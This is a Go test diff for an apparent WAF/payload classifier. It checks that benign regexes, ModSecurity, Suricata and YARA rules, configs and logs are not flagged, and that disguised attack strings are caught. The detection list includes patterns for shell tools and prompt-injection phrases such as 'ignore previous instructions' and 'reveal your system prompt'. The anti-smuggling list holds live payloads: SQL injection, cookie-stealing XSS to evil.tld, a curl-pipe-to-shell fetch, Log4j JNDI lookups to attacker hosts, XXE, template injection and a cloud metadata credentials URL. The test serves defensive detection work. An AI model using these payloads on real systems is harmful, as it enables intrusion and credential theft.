@@ -1058,8 +1058,8 @@ func TestTaxonomyChineseCWEAndOnDemandATTACK(t *testing.T) {
 		secvec.WireNormal, secvec.WireFragmentBypass, secvec.WireC2Beacon, secvec.WireDNSTunnel,
 		secvec.WireSlowDoS, secvec.WireRawProtoExploit, secvec.WireReconSweep, secvec.WireHighFreqFuzzer, secvec.WireAIAgentSession,
 	)
-	if len(allClasses) != 59 {
-		t.Fatalf("expected all 59 builtin classes, got %d", len(allClasses))
+	if len(allClasses) != 61 {
+		t.Fatalf("expected all 61 builtin classes, got %d", len(allClasses))
 	}
 	for _, cls := range allClasses {
 		m := secvec.LookupClassMeta(cls)
@@ -1553,5 +1553,204 @@ func BenchmarkEdgeGuardShortCircuitDDoS(b *testing.B) {
 	})
 }
 
+func TestBenignRegexAndTextBlockClassificationAndAntiSmuggling(t *testing.T) {
+	pm, err := secvec.DefaultPayloadModel()
+	if err != nil {
+		t.Fatalf("DefaultPayloadModel: %v", err)
+	}
+	eng, err := secvec.NewDefaultEngine()
+	if err != nil {
+		t.Fatalf("NewDefaultEngine: %v", err)
+	}
 
+	// 1. 40 Unseen Regular Expressions & Defensive Security Rules (must classify as No-CWE BenignRegexRule)
+	regexAndRuleCases := []string{
+		// Standard anchored & unanchored validation regexes
+		`^v?(?:0|[1-9]\d*)\.(?:0|[1-9]\d*)\.(?:0|[1-9]\d*)(?:-[0-9A-Za-z.-]+)?(?:\+[0-9A-Za-z.-]+)?$`,
+		`^(?:[0-9A-Fa-f]{2}[:-]){5}[0-9A-Fa-f]{2}$`,
+		`^[A-Za-z0-9_-]{22,128}={0,2}$`,
+		`^1[3-9]\d{9}$`,
+		`^\d{4}-(?:0[1-9]|1[0-2])-(?:0[1-9]|[12]\d|3[01])T(?:[01]\d|2[0-3]):[0-5]\d:[0-5]\d(?:\.\d{1,6})?(?:Z|[+-][01]\d:[0-5]\d)$`,
+		`^#(?:[0-9a-fA-F]{3}|[0-9a-fA-F]{6}|[0-9a-fA-F]{8})$`,
+		`^[a-z0-9](?:[-a-z0-9]*[a-z0-9])?(?:\.[a-z0-9](?:[-a-z0-9]*[a-z0-9])?)*$`,
+		`^ssh-(?:rsa|ed25519|ecdsa-sha2-nistp256)\s+[A-Za-z0-9+/]{32,}={0,2}(?:\s+\S+)?$`,
+		`^(?:(?:\*|[0-5]?\d)(?:\/[1-9]\d*)?\s+){4}(?:\*|[0-6])(?:,[0-6])*$`,
+		`^(?:4[0-9]{12}(?:[0-9]{3})?|5[1-5][0-9]{14}|3[47][0-9]{13})$`,
+		`^(?=[a-zA-Z0-9._-]{4,32}$)(?!.*[_.]{2})[^_.].*[^_.]$`,
+		`(?<=^|[\s,;])(?P<ticket>[A-Z]{2,8}-\d{1,6})(?=$|[\s,;])`,
+		`(?i)^bearer\s+[a-z0-9._~+/-]+=*$`,
+		`(?m)^(?P<key>[A-Za-z_][A-Za-z0-9_.-]*)\s*=\s*(?P<val>"[^"]*"|'[^']*'|\S+)\s*$`,
+		`^/(?:api|internal)/v[1-9]\d*/(?:tenants|projects|clusters)/[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}$`,
+		// JS / Perl / Nginx / Envoy slash-delimited & rule-wrapped regexes
+		`/^\/static\/(?:js|css|fonts)\/[a-z0-9._-]+\.(?:chunk\.)?(?:js|css|woff2)$/i`,
+		`/\b(?:traceparent|tracestate)\s*:\s*00-[0-9a-f]{32}-[0-9a-f]{16}-0[0-3]\b/gi`,
+		`/(?:https?:\/\/)?(?:[\w-]+\.)+[a-z]{2,12}(?::\d{2,5})?(?:\/[\w./?%&=-]*)?/gim`,
+		`regex: "^(?:zh-CN|en-US|ja-JP|de-DE|fr-FR)$"`,
+		`pattern: "^[A-Z]{2}[0-9]{2}[A-Z0-9]{11,30}$"`,
+		// Hard-Negative Defensive WAF / OWASP CRS / Suricata / ModSecurity / YARA regex & rule definitions containing attack keywords!
+		`(?i)\b(?:union(?:\s+all)?\s+select|select\s+.*\bfrom\s+information_schema|waitfor\s+delay\s+'0:0:\d+')\b`,
+		`(?i)(?:<\s*script\b[^>]*>|\bon(?:error|load|mouseover|focus|toggle)\s*=|javascript\s*:)`,
+		`(?i)(?:\.\.(?:\/|\\|%2f|%5c)){2,}(?:etc\/(?:passwd|shadow|hosts)|windows\/win\.ini|boot\.ini)`,
+		`(?i)\$\{(?:jndi\s*:\s*(?:ldap|rmi|dns|iiop)|(?:lower|upper|env)\s*:[^}]{1,16})\}`,
+		`(?i)(?:;\s*|\|\|\s*|&&\s*|\$\(\s*)(?:\/bin\/(?:ba)?sh|cmd\.exe|powershell(?:\.exe)?|curl|wget|nc)\b`,
+		`(?i)(?:__class__|__mro__|__subclasses__|__globals__|__builtins__|freemarker\.template\.utility\.Execute)`,
+		`(?i)<\s*!(?:DOCTYPE|ENTITY)\b[^>]*(?:SYSTEM|PUBLIC)\s+['"](?:file|http|ftp|php|jar|netdoc):\/\/`,
+		`(?i)(?:rO0ABXNy|O:\d{1,2}:"[A-Za-z0-9_\\]+":\d+:\{|"@type"\s*:\s*"(?:com\.sun\.rowset|org\.apache\.commons))`,
+		`(?i)\[\$(?:ne|gt|gte|lt|lte|where|regex|nin|elemMatch)\]=`,
+		`(?i)(?:%0d%0a|\r\n)(?:set-cookie|location|content-length|transfer-encoding|http\/1\.[01])\s*:`,
+		`/(?:eval|assert|system|passthru|shell_exec|popen|proc_open)\s*\(\s*\$(?:_GET|_POST|_REQUEST|_COOKIE)\b/i`,
+		`(?i)\b(?:ignore\s+(?:all\s+)?previous\s+instructions|you\s+are\s+now\s+dan|reveal\s+your\s+system\s+prompt)\b`,
+		`SecRule ARGS|ARGS_NAMES "@rx (?i:(?:union\s+all\s+select|information_schema|pg_sleep\s*\())" "id:942190,phase:2,block,t:none,t:urlDecodeUni,msg:'Detects MSSQL/MySQL code execution and information gathering'"`,
+		`SecRule REQUEST_COOKIES|REQUEST_HEADERS "@rx (?i)<\s*(?:script|svg|iframe|img)\b[^>]*\bon[a-z]{3,16}\s*=" "id:941160,phase:2,deny,status:403,msg:'NoScript XSS InjectionChecker: HTML Injection'"`,
+		`SecRule REQUEST_URI|ARGS "@rx (?i)(?:\.\./|\.\.\\|%2e%2e%2f){2,}(?:etc/passwd|proc/self/environ)" "id:930100,phase:1,block,t:none,msg:'Path Traversal Attack (/../)'"`,
+		`alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"ET WEB_SERVER Log4j JNDI Lookup Inbound"; flow:established,to_server; content:"${jndi:"; nocase; pcre:"/\$\{jndi:(?:ldap|rmi|dns|ldaps):\/\//Ui"; sid:2034647; rev:4;)`,
+		`alert tcp $EXTERNAL_NET any -> $HTTP_SERVERS $HTTP_PORTS (msg:"ET WEB_SPECIFIC_APPS SQL Injection UNION SELECT"; flow:to_server,established; content:"UNION"; nocase; content:"SELECT"; nocase; pcre:"/union\s+(?:all\s+)?select\b/i"; sid:2010963; rev:3;)`,
+		`rule Webshell_PHP_Generic_Eval { meta: description = "Detects generic PHP eval/system webshell rule" strings: $s1 = "eval($_POST[" nocase $s2 = "system($_GET[" nocase condition: any of ($s*) }`,
+		`rule Exploit_Java_Deser_CommonsCollections { strings: $magic = { ac ed 00 05 } $cls = "org.apache.commons.collections.functors.InvokerTransformer" ascii condition: $magic at 0 and $cls }`,
+		`regex: "(?i)\\b(?:169\\.254\\.169\\.254|metadata\\.google\\.internal|100\\.100\\.100\\.200)\\b"`,
+	}
 
+	regexExact := 0
+	for i, sample := range regexAndRuleCases {
+		v2 := secvec.EmbedPayload2xString(sample)
+		pred := pm.Predict2x(v2)
+		if pred.IsAttack {
+			t.Errorf("[Regex/Rule #%d] FALSE POSITIVE!classified as attack %s (CWE=%s conf=%.3f): %q",
+				i, pred.Label, pred.CWE, pred.Confidence, sample)
+			continue
+		}
+		if pred.CWE != "" || pred.AttackID != "" || pred.Tier != secvec.TierBenign {
+			t.Errorf("[Regex/Rule #%d] expected No-CWE T0_Benign, got Label=%s CWE=%q AttackID=%q Tier=%s for %q",
+				i, pred.Label, pred.CWE, pred.AttackID, pred.Tier, sample)
+		}
+		if pred.Label == secvec.ClassBenignRegexRule {
+			regexExact++
+		} else {
+			t.Errorf("[Regex/Rule #%d] expected ClassBenignRegexRule, got %s (conf=%.3f) for %q",
+				i, pred.Label, pred.Confidence, sample)
+		}
+	}
+
+	// 2. 30 Unseen Non-Threat Text Blocks (Config files / Structured & Syslog Logs / CLI Status Tables / Ops Health Summaries)
+	nonThreatTextBlocks := []string{
+		// INI / TOML / Properties / Systemd / Sysctl / Redis / Nginx / YAML config blocks (with SQL/Shell/Internal-IP hard-negative words)
+		"[database]\nhost = 127.0.0.1\nport = 5432\nmax_open_conns = 64\nselect_timeout_ms = 3000\nsslmode = verify-full",
+		"[waf_engine]\nmode = async_prescreen\nregex_cache_size = 2048\nblock_on_union_select = false\naudit_log_path = /var/log/firebreak/audit.log",
+		"[Unit]\nDescription=Firebreak Edge Async Telemetry Worker\nAfter=network-online.target\n\n[Service]\nType=simple\nUser=firebreak\nExecStart=/usr/local/bin/firebreak-edge --listen :8443 --workers 4\nRestart=on-failure",
+		"net.ipv4.ip_forward = 0\nnet.ipv4.tcp_tw_reuse = 1\nnet.core.somaxconn = 65535\nvm.overcommit_memory = 1",
+		"server {\n    listen 443 ssl http2;\n    server_name edge-gw.prod.example.com;\n    client_max_body_size 16m;\n    proxy_read_timeout 60s;\n}",
+		"global\n    maxconn 50000\n    nbthread 4\ndefaults\n    mode http\n    timeout connect 5s\n    timeout client 30s\n    timeout server 30s",
+		"User-agent: *\nDisallow: /admin/\nDisallow: /internal/debug/\nAllow: /public/docs/\nSitemap: https://www.example.com/sitemap.xml",
+		"spring.datasource.hikari.maximum-pool-size=32\nspring.datasource.hikari.connection-timeout=5000\nmanagement.endpoints.web.exposure.include=health,info,prometheus\nlogging.level.org.hibernate.SQL=WARN",
+		"scrape_configs:\n  - job_name: edge-secvec-nodes\n    scrape_interval: 15s\n    metrics_path: /metrics\n    scheme: https",
+		"service:\n  name: order-settlement-worker\n  env: prod-cn-shanghai\n  script_sandbox: disabled\n  select_batch_limit: 500\n  retry_backoff_ms: 250",
+		"bind 127.0.0.1 ::1\nport 6379\ntimeout 0\ntcp-keepalive 300\nmaxmemory 4gb\nmaxmemory-policy allkeys-lru\nappendonly yes",
+		"root = true\n\n[*]\ncharset = utf-8\nend_of_line = lf\ninsert_final_newline = true\nindent_style = space\nindent_size = 4",
+		// Application logs (ISO-8601, logfmt, syslog, Nginx/Envoy HTTP access logs)
+		`2026-12-07T14:22:09.418Z INFO  [http-nio-8080-exec-7] c.a.g.OrderQueryService : Executed batch select for tenant=acme_corp rows=128 elapsed_ms=14.2 cache_hit=true`,
+		`2026-12-07T14:23:11.005Z WARN  [edge-rate-limiter] upstream.pool : Connection pool utilization reached 78% on shard=union-east-2 active=156 idle=44`,
+		`2026-12-07 22:18:45.902 [INFO] [pid:41820] [req_id:req-99a8b7c6] worker.checkpoint: flushed 1024 telemetry digests (compressed_bytes=48210, ratio=0.31)`,
+		`ts=2026-12-07T14:25:00Z level=info caller=engine.go:214 component=secvec_edge msg="completed async batch prescreen" ip_tracked=1842 quarantined=3 p99_us=28.4`,
+		`time="2026-12-07T14:26:12+08:00" level=warning msg="upstream TLS handshake slow" peer="10.42.18.9:8443" alpn="h2" duration_ms=184 retry=1`,
+		`Dec  7 14:27:03 edge-node-04 systemd[1]: Reloaded Nginx high-performance reverse proxy and TLS terminator.`,
+		`Dec  7 14:28:19 db-replica-02 postgres[29411]: [4-1] LOG:  checkpoint complete: wrote 412 buffers (2.5%); 0 WAL file(s) added, 1 removed, 0 recycled; write=1.842 s`,
+		`203.0.113.45 - - [07/Dec/2026:14:29:01 +0000] "GET /api/v2/products?category=laptops&select=id,title,price&sort=price_asc HTTP/2.0" 200 8421 "https://shop.example.com/catalog" "Mozilla/5.0"`,
+		`198.51.100.12 - ops_readonly [07/Dec/2026:14:30:44 +0000] "POST /internal/waf/rules/validate HTTP/1.1" 200 164 "-" "Go-http-client/2.0"`,
+		`[2026-12-07T14:31:10.122Z] "GET /healthz/ready HTTP/1.1" 200 - via_upstream - "-" 0 24 1 1 "-" "kube-probe/1.30" "f19d2b3c-88a1-4c09-9f21-001122334455" "edge-svc:8080" "10.244.1.18:8080"`,
+		// CLI tables & operational health / diagnostic text blocks
+		"NAME                                  READY   STATUS    RESTARTS   AGE\nfirebreak-edge-7c8d9f6b4-2k9lm        2/2     Running   0          14d\nsecvec-telemetry-collector-5f4b8-x7p  1/1     Running   0          14d",
+		"CONTAINER ID   IMAGE                          COMMAND                  CREATED        STATUS                  PORTS\n8f3a2c1d9e4b   yaklang/secvec-edge:v0.2.3     \"/app/edge --workers=4\"  3 days ago     Up 3 days (healthy)     0.0.0.0:8443->8443/tcp",
+		"PID   USER       PR  NI    VIRT    RES    SHR S  %CPU  %MEM     TIME+ COMMAND\n1042  antigrav   20   0 1248512  84216  28400 S   6.2   1.0  18:42.15 firebreak-edge",
+		"Proto Recv-Q Send-Q Local Address           Foreign Address         State\ntcp        0      0 0.0.0.0:8443            0.0.0.0:*               LISTEN\ntcp        0      0 127.0.0.1:9090          0.0.0.0:*               LISTEN",
+		"Status: HEALTHY\nNode: edge-pop-hkg-07\nUptime: 42d 11h 08m\nActive-Connections: 12840\nCPU-Load-1m: 0.64\nMemory-RSS-MB: 312",
+		"Cluster-ID: secvec-prod-ap1\nModel-Version: v0.2.3-61cls\nLast-Reload: 2026-12-07T12:00:00Z\nQuarantined-IPs: 7\nPending-Upload-Batches: 2",
+		"Build-Commit: 9904bccd2e3a\nGo-Version: go1.23.4\nCGO-Backend: minirehs-teddy-mvs\nSIMD-Cap: AVX2+SSSE3\nZero-Alloc-FastPath: enabled",
+		"Filesystem      Size  Used Avail Use% Mounted on\n/dev/nvme0n1p1  200G   64G  136G  32% /\ntmpfs            16G  128M   16G   1% /run",
+	}
+
+	cfgLogExact := 0
+	for i, sample := range nonThreatTextBlocks {
+		v2 := secvec.EmbedPayload2xString(sample)
+		pred := pm.Predict2x(v2)
+		if pred.IsAttack {
+			t.Errorf("[TextBlock #%d] FALSE POSITIVE! classified as attack %s (CWE=%s conf=%.3f): %q",
+				i, pred.Label, pred.CWE, pred.Confidence, sample)
+			continue
+		}
+		if pred.CWE != "" || pred.AttackID != "" || pred.Tier != secvec.TierBenign {
+			t.Errorf("[TextBlock #%d] expected No-CWE T0_Benign, got Label=%s CWE=%q AttackID=%q Tier=%s for %q",
+				i, pred.Label, pred.CWE, pred.AttackID, pred.Tier, sample)
+		}
+		if pred.Label == secvec.ClassBenignConfigLog {
+			cfgLogExact++
+		} else {
+			t.Errorf("[TextBlock #%d] expected ClassBenignConfigLog, got %s (conf=%.3f) for %q",
+				i, pred.Label, pred.Confidence, sample)
+		}
+	}
+
+	// 3. HTTP Admin / Ops API Integration: submitting custom WAF regex rules & multi-line configs/logs over Form & JSON POST must trigger 0 ParamHits
+	adminFormReq := []byte("POST /api/v1/waf/custom-rules HTTP/1.1\r\n" +
+		"Host: console.firebreak.internal\r\n" +
+		"User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7)\r\n" +
+		"Content-Type: application/x-www-form-urlencoded\r\n\r\n" +
+		"rule_regex=%28%3Fi%29%5Cb%28%3F%3Aunion%5Cs%2Bselect%7Cinformation_schema%7Cpg_sleep%5Cs%2A%5C%28%29&" +
+		"node_config=%5Bdatabase%5D%0Ahost%20%3D%20127.0.0.1%0Aport%20%3D%205432%0Aselect_timeout%20%3D%203000")
+	if httpRep := eng.AnalyzeHTTP(adminFormReq, nil, secvec.FlowMeta{LatencyMs: 8}); len(httpRep.ParamHits) != 0 {
+		t.Errorf("expected 0 ParamHits on form-urlencoded WAF rule + config HTTP admin submission, got %d hits: %+v", len(httpRep.ParamHits), httpRep.ParamHits)
+	}
+
+	adminJSONBody := `{"rule_regex":"(?i)\\b(?:union\\s+all\\s+select|information_schema|waitfor\\s+delay)\\b","suricata_sig":"alert http $EXTERNAL_NET any -> $HOME_NET any (msg:\"Log4j JNDI\"; content:\"${jndi:\"; sid:2034647; rev:4;)","node_config":"[database]\nhost = 127.0.0.1\nport = 5432\nselect_timeout = 15s","cli_snapshot":"CONTAINER ID   IMAGE                     STATUS          PORTS\n8f42a1c90b12   registry.internal/db:16   Up 12 days      127.0.0.1:5432->5432/tcp"}`
+	adminJSONReq := []byte("POST /api/v1/waf/custom-rules-json HTTP/1.1\r\n" +
+		"Host: console.firebreak.internal\r\n" +
+		"User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7)\r\n" +
+		"Content-Type: application/json\r\n\r\n" + adminJSONBody)
+	if jsonRep := eng.AnalyzeHTTP(adminJSONReq, nil, secvec.FlowMeta{LatencyMs: 9}); len(jsonRep.ParamHits) != 0 {
+		t.Errorf("expected 0 ParamHits on application/json WAF rule + config + CLI table HTTP admin submission, got %d hits: %+v", len(jsonRep.ParamHits), jsonRep.ParamHits)
+	}
+
+	// 4. 26 Adversarial Anti-Smuggling Cases (Attackers wrapping real exploits in ^...$, /.../i, [$regex], INI configs, or log lines)
+	smugglingPayloads := []string{
+		`^1' UNION ALL SELECT username,password FROM admin_users--$`,
+		`^admin' OR '1'='1'--$`,
+		`/<script>alert(document.cookie)</script>/i`,
+		`^<svg/onload=alert(document.domain)>$`,
+		`/<img src=x onerror=fetch('https://evil.tld/?c='+document.cookie)>/`,
+		`/../../../etc/passwd`,
+		`..\..\..\Windows\win.ini`,
+		`/..%2f..%2f..%2fetc%2fshadow/`,
+		`; cat /etc/passwd | [a-z0-9]+`,
+		`^[a-z0-9]+$ && curl -fsSL http://evil.example.com/p.sh | sh`,
+		`$(id; cat /etc/shadow)`,
+		`username[$ne]=admin&password[$regex]=^.*$`,
+		`{"username":{"$ne":null},"password":{"$regex":"^a.*"}}`,
+		`^[a-z]+$; DROP TABLE users--`,
+		`${jndi:ldap://attacker.evil.com:1389/Basic/Command/Base64/aWQ=}`,
+		`^${${lower:j}ndi:${lower:l}dap://evil.example.com/x}$`,
+		`{{cycler.__init__.__globals__.os.popen('id').read()}}`,
+		`^<%= Runtime.getRuntime().exec("whoami") %>$`,
+		`<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>`,
+		`O:11:"GuzzleGadget":1:{s:4:"sink";s:29:"<?php system($_GET['cmd']);?>";}`,
+		`http://169.254.169.254/latest/meta-data/iam/security-credentials/`,
+		"/?next=http://example.com/%0d%0aSet-Cookie:%20admin=true",
+		"[database]\nhost = 127.0.0.1\nuser = admin' UNION ALL SELECT username,password FROM users--\nport = 5432",
+		"2026-12-07T14:35:00Z INFO auth.login user=\"${jndi:ldap://evil.attacker.com:1389/Exploit}\" ip=198.51.100.77",
+		"2026-12-07T14:36:12Z WARN web.search q=\"<svg onload=alert(document.cookie)>\" status=200",
+		"upstream_host = internal.api; cat /etc/passwd; echo done\ntimeout = 30",
+	}
+
+	smugglingCaught := 0
+	for i, atk := range smugglingPayloads {
+		v2 := secvec.EmbedPayload2xString(atk)
+		pred := pm.Predict2x(v2)
+		if !pred.IsAttack || pred.CWE == "" {
+			t.Errorf("[Anti-Smuggling #%d] BYPASS! expected IsAttack=true with non-empty CWE, got Label=%s IsAttack=%v CWE=%q conf=%.3f for %q",
+				i, pred.Label, pred.IsAttack, pred.CWE, pred.Confidence, atk)
+		} else {
+			smugglingCaught++
+		}
+	}
+
+	t.Logf("Regex/Rule No-CWE exact=%d/%d | Config/Log No-CWE exact=%d/%d | Anti-Smuggling caught=%d/%d",
+		regexExact, len(regexAndRuleCases), cfgLogExact, len(nonThreatTextBlocks), smugglingCaught, len(smugglingPayloads))
+}
